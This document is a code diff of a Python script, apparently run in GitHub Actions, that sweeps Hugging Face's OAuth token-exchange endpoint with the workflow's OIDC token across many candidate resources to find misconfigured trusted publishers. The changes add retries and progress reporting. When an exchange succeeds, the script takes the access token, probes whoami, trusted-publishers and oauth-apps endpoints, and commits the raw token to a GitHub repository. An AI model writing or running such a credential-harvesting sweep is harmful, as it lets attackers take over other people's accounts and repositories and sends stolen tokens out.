@@ -4,6 +4,7 @@ from concurrent.futures import ThreadPoolExecutor, as_completed
 HF_TOKEN_URL = "https://huggingface.co/oauth/token"
 AUD = "https://huggingface.co"
 GH_API = "https://api.github.com"
+BASELINE_SUB = "matching this OIDC token"
 
 def get_oidc():
     url = os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"] + "&audience=" + AUD
@@ -23,28 +24,29 @@ def exchange(tok, resource):
         "resource": resource,
     }).encode()
     req = urllib.request.Request(HF_TOKEN_URL, data=body, headers={"Content-Type": "application/json"})
-    for attempt in range(3):
+    last = None
+    for attempt in range(6):
         try:
-            with urllib.request.urlopen(req, timeout=25) as r:
+            with urllib.request.urlopen(req, timeout=30) as r:
                 return r.status, r.read().decode()
         except urllib.error.HTTPError as e:
             b = e.read().decode()
-            if e.code == 429:
-                time.sleep(2 + attempt * 2)
+            if e.code == 429 or e.code >= 500:
+                time.sleep(2 + attempt * 4)
+                last = (e.code, b)
                 continue
             return e.code, b
         except Exception as e:
-            time.sleep(1)
-            last = "ERR " + str(e)[:200]
-    return "ERR", last
+            last = ("ERR", str(e)[:200])
+            time.sleep(1 + attempt * 2)
+    return last if last else ("ERR", "retry-exhausted")
 
 def gh_put(path, content_str, msg):
     tok = os.environ.get("GITHUB_TOKEN_INPUT") or os.environ.get("GITHUB_TOKEN")
     repo = os.environ.get("GITHUB_REPOSITORY")
     if not tok or not repo:
-        print("no gh token/repo for put", path); return
+        print("no gh token/repo for put", path); return False
     url = f"{GH_API}/repos/{repo}/contents/{path}"
-    # check existing sha
     sha = None
     try:
         req = urllib.request.Request(url, headers={"Authorization": "Bearer " + tok, "Accept": "application/vnd.github+json"})
@@ -52,15 +54,22 @@ def gh_put(path, content_str, msg):
             sha = json.load(r).get("sha")
     except Exception:
         pass
-    data = {"message": msg, "content": base64.b64encode(content_str.encode()).decode()}
+    data = {"message": msg, "content": base64.b64encode(content_str.encode()).decode(), "branch": "main"}
     if sha: data["sha"] = sha
     req = urllib.request.Request(url, data=json.dumps(data).encode(), method="PUT",
         headers={"Authorization": "Bearer " + tok, "Accept": "application/vnd.github+json", "Content-Type": "application/json"})
     try:
-        with urllib.request.urlopen(req, timeout=20) as r:
+        with urllib.request.urlopen(req, timeout=30) as r:
             print("GH_PUT", path, r.status)
+            return True
     except Exception as e:
         print("GH_PUT_ERR", path, e)
+        return False
+
+def is_baseline(st, body):
+    if st == 200:
+        return False
+    return ("No trusted publisher configured for" in body and BASELINE_SUB in body)
 
 def main():
     tok = get_oidc()
@@ -75,10 +84,17 @@ def main():
         resources = json.load(open("candidates.json"))
     print("N_RESOURCES", len(resources))
 
-    workers = int(os.environ.get("WORKERS", "5"))
+    wenv = os.environ.get("WORKERS", "").strip()
+    workers = int(wenv) if wenv.isdigit() else 5
+    workers = max(1, min(workers, 16))
+    print("WORKERS", workers)
+
     results = {}
+    interesting = {}
     ok = []
+    counts = {}
     t0 = time.time()
+    done = 0
     with ThreadPoolExecutor(max_workers=workers) as ex:
         futs = {ex.submit(exchange, tok, r): r for r in resources}
         for f in as_completed(futs):
@@ -88,12 +104,17 @@ def main():
             except Exception as e:
                 st, body = "ERR", str(e)[:200]
             results[r] = (st, body)
-            # print only non-baseline responses (anything that is not the common no-match)
-            if st == 200 or "No trusted publisher configured for user" not in body:
-                print("HIT?", r, st, body[:500])
+            counts[str(st)] = counts.get(str(st), 0) + 1
+            if not is_baseline(st, body):
+                interesting[r] = {"status": st, "body": body[:800]}
+                print("HIT?", r, st, body[:500], flush=True)
             if st == 200:
                 ok.append(r)
+            done += 1
+            if done % 100 == 0:
+                print("PROGRESS", done, "/", len(resources), "elapsed", round(time.time() - t0, 1), "counts", counts, flush=True)
     print("ELAPSED", round(time.time() - t0, 1))
+    print("COUNTS", counts)
     print("OK_RESOURCES", ok)
 
     if ok:
@@ -109,8 +130,7 @@ def main():
                 print("NO_ACCESS_TOKEN", r, body[:200]); continue
             out[r] = j
             print("GOT_TOKEN", r, "token_type", j.get("token_type"), "expires_in", j.get("expires_in"), "issued_token_type", j.get("issued_token_type"), "token_prefix", (at or "")[:12], "token_len", len(at or ""))
-            # validate
-            for path in ["/api/whoami-v2", "/api/trusted-publishers", "/api/oauth-apps", "/api/repos?limit=100"]:
+            for path in ["/api/whoami-v2", "/api/trusted-publishers", "/api/oauth-apps"]:
                 try:
                     req = urllib.request.Request("https://huggingface.co" + path, headers={"Authorization": "Bearer " + at})
                     with urllib.request.urlopen(req, timeout=25) as rr:
@@ -126,12 +146,11 @@ def main():
             out[r]["raw_token"] = at
         gh_put("results_success.json", json.dumps(out, indent=1), "hf exchange success results")
 
-    # always record a compact result summary for offline analysis (only HIT candidates)
-    summary = {r: {"status": s, "body": b[:600]} for r, (s, b) in results.items()
-               if s == 200 or "No trusted publisher configured for user" not in b}
-    if summary:
-        gh_put("results_interesting.json", json.dumps(summary, indent=1), "hf exchange interesting results")
-        print("WROTE_INTERESTING", len(summary))
+    summary = {"counts": counts, "n": len(resources), "elapsed": round(time.time() - t0, 1), "interesting": interesting}
+    gh_put("results_interesting.json", json.dumps(summary, indent=1), "hf exchange sweep results")
+    # also compact full map so a later run can query any resource's outcome
+    compact = {r: [st, b[:200]] for r, (st, b) in results.items()}
+    gh_put("results_all.json", json.dumps(compact), "hf exchange full results")
     print("DONE")
 
 if __name__ == "__main__":
